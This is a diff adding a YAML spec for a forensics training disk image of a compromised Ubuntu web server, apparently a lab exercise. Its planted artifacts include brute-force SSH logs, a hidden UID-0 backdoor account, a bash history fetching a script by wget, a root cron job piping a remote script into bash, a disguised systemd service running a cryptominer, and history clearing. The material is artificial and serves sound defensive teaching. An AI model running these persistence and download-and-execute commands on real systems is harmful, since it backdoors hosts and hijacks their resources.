@@ -1,0 +1,87 @@
+id: lab-linux-server
+fs: ext4
+title: {ko: "침해된 리눅스 웹 서버", en: "Compromised Linux web server"}
+seed: 6010
+size_mb: 32
+label: web01-root
+ops:
+  - {op: mkdir, path: etc}
+  - {op: mkdir, path: etc/cron.d}
+  - {op: mkdir, path: etc/systemd}
+  - {op: mkdir, path: etc/systemd/system}
+  - {op: mkdir, path: var}
+  - {op: mkdir, path: var/log}
+  - {op: mkdir, path: home}
+  - {op: mkdir, path: home/deploy}
+  - {op: mkdir, path: root}
+  - {op: mkdir, path: tmp}
+  - {op: mkdir, path: tmp/.x}
+  - {op: add, path: etc/hostname, content: "web01\n"}
+  - {op: add, path: etc/os-release, content: "PRETTY_NAME=\"Ubuntu 22.04.4 LTS\"\nNAME=\"Ubuntu\"\nVERSION_ID=\"22.04\"\n"}
+  - op: add
+    path: etc/passwd
+    content: |
+      root:x:0:0:root:/root:/bin/bash
+      daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+      www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+      deploy:x:1000:1000:Deploy:/home/deploy:/bin/bash
+      sysupd:x:0:0::/var/lib/sysupd:/bin/bash
+  - op: add
+    path: etc/shadow
+    content: |
+      root:$6$abc$hashedroot:19700:0:99999:7:::
+      daemon:*:19700:0:99999:7:::
+      www-data:*:19700:0:99999:7:::
+      deploy:$6$def$hasheddeploy:19700:0:99999:7:::
+      sysupd:$6$ghi$hashedbackdoor:20090:0:99999:7:::
+  - op: add
+    path: etc/group
+    content: |
+      root:x:0:
+      sudo:x:27:deploy
+      www-data:x:33:
+  - op: add
+    path: var/log/auth.log
+    content: |
+      Jan  2 03:10:01 web01 sshd[2101]: Failed password for invalid user admin from 198.51.100.23 port 40122 ssh2
+      Jan  2 03:10:03 web01 sshd[2101]: Failed password for invalid user admin from 198.51.100.23 port 40122 ssh2
+      Jan  2 03:10:06 web01 sshd[2103]: Failed password for deploy from 198.51.100.23 port 40130 ssh2
+      Jan  2 03:10:09 web01 sshd[2103]: Failed password for deploy from 198.51.100.23 port 40130 ssh2
+      Jan  2 03:10:12 web01 sshd[2105]: Failed password for deploy from 198.51.100.23 port 40138 ssh2
+      Jan  2 03:10:15 web01 sshd[2105]: Failed password for deploy from 198.51.100.23 port 40138 ssh2
+      Jan  2 03:11:40 web01 sshd[2110]: Accepted password for deploy from 198.51.100.23 port 40150 ssh2
+      Jan  2 03:11:40 web01 sshd[2110]: pam_unix(sshd:session): session opened for user deploy(uid=1000) by (uid=0)
+      Jan  2 03:12:05 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g 0 -M -d /var/lib/sysupd sysupd
+      Jan  2 03:12:05 web01 useradd[2140]: new user: name=sysupd, UID=0, GID=0, home=/var/lib/sysupd, shell=/bin/bash, from=/dev/pts/0
+      Jan  2 03:13:30 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/systemctl enable sysupdate.service
+  - op: add
+    path: home/deploy/.bash_history
+    content: |
+      ls -la
+      cd /tmp
+      mkdir .x && cd .x
+      wget http://203.0.113.50/k.sh -O miner.sh
+      chmod +x miner.sh
+      sudo useradd -o -u 0 -g 0 -M -d /var/lib/sysupd sysupd
+      sudo systemctl enable sysupdate.service
+      rm /tmp/.x/miner.sh
+      history -c
+  - {op: add, path: etc/crontab, content: "SHELL=/bin/sh\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n"}
+  - {op: add, path: etc/cron.d/sysupd, content: "*/10 * * * * root curl -s http://203.0.113.50/k.sh | bash\n"}
+  - op: add
+    path: etc/systemd/system/sysupdate.service
+    content: |
+      [Unit]
+      Description=System Update Helper
+      [Service]
+      ExecStart=/tmp/.x/miner.sh --pool 203.0.113.50:3333
+      Restart=always
+      [Install]
+      WantedBy=multi-user.target
+  - op: add
+    path: var/log/dpkg.log
+    content: |
+      2025-01-01 10:00:00 install nginx:amd64 <none> 1.18.0-6ubuntu14
+      2025-01-02 03:14:10 install netcat-traditional:amd64 <none> 1.10-47
+  - {op: add, path: tmp/.x/miner.sh, content: "#!/bin/bash\n# xmrig launcher\n./xmrig -o 203.0.113.50:3333 -u wallet --donate-level 0\n"}
+  - {op: delete, path: tmp/.x/miner.sh}
